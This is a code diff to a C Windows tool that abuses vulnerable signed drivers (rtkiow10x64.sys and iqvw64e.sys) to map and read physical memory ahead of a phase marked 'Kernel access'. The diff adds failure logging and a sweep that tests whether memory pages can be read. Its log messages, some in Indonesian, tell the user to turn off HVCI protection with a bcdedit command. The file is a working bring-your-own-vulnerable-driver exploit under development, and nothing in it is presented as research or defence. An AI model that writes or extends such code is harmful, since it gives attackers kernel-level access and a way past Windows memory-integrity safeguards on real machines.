@@ -321,6 +321,8 @@ typedef struct {
     ULONG     size;
 } PHYS_MAPPING;
 
+static int g_PhysReadFails = 0;
+
 static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
 {
     ULONG mapSz = (sz + 0xFFF) & ~0xFFF;
@@ -329,7 +331,12 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
 
     if (g_VulnType == VULN_RTKIO) {
         ULONG_PTR va = 0;
-        if (!PhysMap_Rtkio(alignPA, mapSz, &va)) return FALSE;
+        if (!PhysMap_Rtkio(alignPA, mapSz, &va)) {
+            if (g_PhysReadFails++ == 0)
+                LogWarn("First PhysMap_Rtkio fail at PA=0x%llX (err=%lu)",
+                    (unsigned long long)alignPA, GetLastError());
+            return FALSE;
+        }
         __try {
             RtlCopyMemory(buf, (PVOID)(va + off), sz);
         } __except(EXCEPTION_EXECUTE_HANDLER) {
@@ -341,7 +348,12 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
     }
     else if (g_VulnType == VULN_NAL) {
         ULONG_PTR kva, uva;
-        if (!PhysMap_Nal(alignPA, mapSz, &kva, &uva)) return FALSE;
+        if (!PhysMap_Nal(alignPA, mapSz, &kva, &uva)) {
+            if (g_PhysReadFails++ == 0)
+                LogWarn("First PhysMap_Nal fail at PA=0x%llX (err=%lu)",
+                    (unsigned long long)alignPA, GetLastError());
+            return FALSE;
+        }
         __try {
             RtlCopyMemory(buf, (PVOID)(uva + off), sz);
         } __except(EXCEPTION_EXECUTE_HANDLER) {
@@ -1137,6 +1149,30 @@ int wmain(int argc, wchar_t *argv[])
         LogFail("No BYOVD driver could be loaded");
         printf("       Taruh rtkiow10x64.sys atau iqvw64e.sys di folder yang sama\n");
         goto fail;
+    }
+
+    /* Quick physical memory sanity test */
+    {
+        UCHAR testBuf[16] = {0};
+        BOOL testOk = PhysRead(0x1000, testBuf, 16);
+        if (testOk) {
+            LogOk("Physical memory access verified (read 0x1000 OK)");
+        } else {
+            LogFail("Physical memory read FAILED at 0x1000 (err=%lu)",
+                GetLastError());
+            LogWarn("BYOVD driver loaded but cannot access physical memory");
+            LogWarn("Kemungkinan: HVCI masih aktif atau driver diblokir");
+            LogWarn("Coba: bcdedit /set hypervisorlaunchtype off && restart");
+            goto cleanup;
+        }
+
+        /* Count how many pages are readable in first 2MB */
+        int readable = 0, total = 0;
+        for (ULONG_PTR a = 0x1000; a < 0x200000; a += 0x1000) {
+            total++;
+            if (PhysRead(a, testBuf, 16)) readable++;
+        }
+        LogInfo("Memory access test: %d/%d pages readable in 0-2MB", readable, total);
     }
 
     /* ======== PHASE 2: Kernel access ======== */
